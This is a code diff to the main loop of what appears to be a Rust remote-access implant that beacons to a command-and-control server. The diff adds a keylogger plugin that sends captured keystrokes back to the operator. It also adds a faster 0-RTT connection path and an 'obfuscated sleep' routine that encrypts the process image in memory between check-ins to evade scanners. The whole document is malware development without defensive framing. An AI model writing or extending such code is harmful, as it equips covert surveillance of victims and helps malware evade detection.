@@ -5,7 +5,6 @@ use anyhow::Result;
 use std::sync::Arc;
 use std::time::Duration;
 use tokio::sync::{RwLock, mpsc};
-use tokio::time;
 
 mod config;
 mod persistence;
@@ -14,6 +13,7 @@ mod sys;
 mod bench;
 mod transport;
 mod dispatcher;
+pub mod sleep_obf;
 
 #[cfg(windows)]
 struct SchedulerPeriodGuard;
@@ -115,6 +115,9 @@ async fn run_main() -> Result<()> {
         active_connection.clone(),
     )));
     plugin_manager.register(Box::new(plugins::TrollPlugin::new()));
+    plugin_manager.register(Box::new(plugins::KeyloggerPlugin::new(
+        response_sender.clone()
+    )));
 
     let plugin_manager = Arc::new(RwLock::new(plugin_manager));
     let mut consecutive_failures = 0i32;
@@ -132,14 +135,29 @@ async fn run_main() -> Result<()> {
 
         tracing::debug!("Attempting to connect to {}", cfg.server_addr);
         match endpoint.connect(cfg.server_addr, &cfg.server_name) {
-            Ok(connecting) => match connecting.await {
-                Ok(connection) => {
-                    tracing::debug!("Connected to server!");
-                    let handle_res = dispatcher::handle_connection(
-                        connection.clone(),
-                        plugin_manager.clone(),
-                        &mut response_receiver,
-                        active_connection.clone(),
+            Ok(connecting) => {
+                let connection = match connecting.into_0rtt() {
+                    Ok((conn, _zero_rtt_accepted)) => {
+                        tracing::debug!("Connected to server via 0-RTT!");
+                        conn
+                    }
+                    Err(connecting) => match connecting.await {
+                        Ok(conn) => {
+                            tracing::debug!("Connected to server via 1-RTT!");
+                            conn
+                        }
+                        Err(e) => {
+                            tracing::error!("Failed to establish connection: {}", e);
+                            continue;
+                        }
+                    }
+                };
+                
+                let handle_res = dispatcher::handle_connection(
+                    connection.clone(),
+                    plugin_manager.clone(),
+                    &mut response_receiver,
+                    active_connection.clone(),
                     )
                     .await;
                     *active_connection.write().await = None;
@@ -172,8 +190,6 @@ async fn run_main() -> Result<()> {
                     // Gracefully close connection after check-in/streaming is finished
                     connection.close(0u32.into(), b"beacon_complete");
                     let _ = endpoint.wait_idle().await;
-                }
-                Err(e) => tracing::error!("Failed to establish connection: {}", e),
             },
             Err(e) => tracing::error!("Failed to initiate connection: {}", e),
         }
@@ -201,6 +217,13 @@ async fn run_main() -> Result<()> {
         let final_sleep = (sleep_time * (1.0 + jitter_pct)).max(0.1);
 
         tracing::debug!("Sleeping for {:.2} seconds...", final_sleep);
-        time::sleep(Duration::from_secs_f64(final_sleep)).await;
+        let sleep_duration = Duration::from_secs_f64(final_sleep);
+        
+        // Use the new obfuscated sleep routine in a blocking task so we don't block the Tokio executor 
+        // while the main thread sleeps and the image is encrypted.
+        tokio::task::spawn_blocking(move || {
+            let _guard = crate::sys::SLEEP_PAUSE.lock().unwrap();
+            crate::sleep_obf::obfuscated_sleep(sleep_duration);
+        }).await.unwrap();
     }
 }
